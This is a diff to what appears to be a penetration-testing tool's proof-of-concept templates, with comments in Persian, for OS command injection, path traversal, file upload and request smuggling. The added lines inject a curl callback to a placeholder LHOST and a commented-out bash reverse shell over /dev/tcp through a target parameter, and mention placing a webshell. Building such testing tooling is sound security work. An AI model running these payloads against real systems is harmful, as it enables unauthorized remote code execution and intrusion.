@@ -92,6 +92,13 @@ time curl -s --get --data-urlencode "{param}=127.0.0.1" "{target}" > /dev/null
 
 # ۲) تزریق sleep (پاسخ باید ~۵ ثانیه طول بکشد)
 time curl -s --get --data-urlencode "{param}=127.0.0.1;sleep 5;" "{target}" > /dev/null
+
+# ۳) اثبات اجرای فرمان با callback (جای LHOST را IP خودتان بگذارید):
+#    python3 -m http.server 8000   ← روی ماشین شما
+curl -s --get --data-urlencode "{param}=127.0.0.1;curl http://LHOST:8000/shs" "{target}"
+
+# ۴) فقط در جلسه‌ی مجاز و به‌صورت دستی — شل تعاملی (ابتدا روی ماشین شما: nc -lvnp 4444):
+# curl -s --get --data-urlencode "{param}=127.0.0.1;bash -i >& /dev/tcp/LHOST/4444 0>&1" "{target}"
 """,
     "CWE-22": """# PoC — Path Traversal (CWE-22)
 # هدف: {target}   پارامتر: {param}
@@ -146,6 +153,8 @@ echo "probe" > probe.php
 curl -s -F "file=@probe.php" "{target}"
 # ۳) اگر مسیر برگشت، آن را GET کنید
 curl -s "{target}/uploads/probe.php"
+# توجه: فایل بالا فقط یک متن است. برای اثبات اجرا همان فایل echo-proof اسکنر کافی است؛
+# فایل با قابلیت اجرای فرمان (webshell) را فقط به‌صورت دستی و در جلسه‌ی مجاز قرار دهید.
 """,
     "CWE-444": """# PoC — HTTP Request Smuggling (CWE-444)
 # هدف: {target}
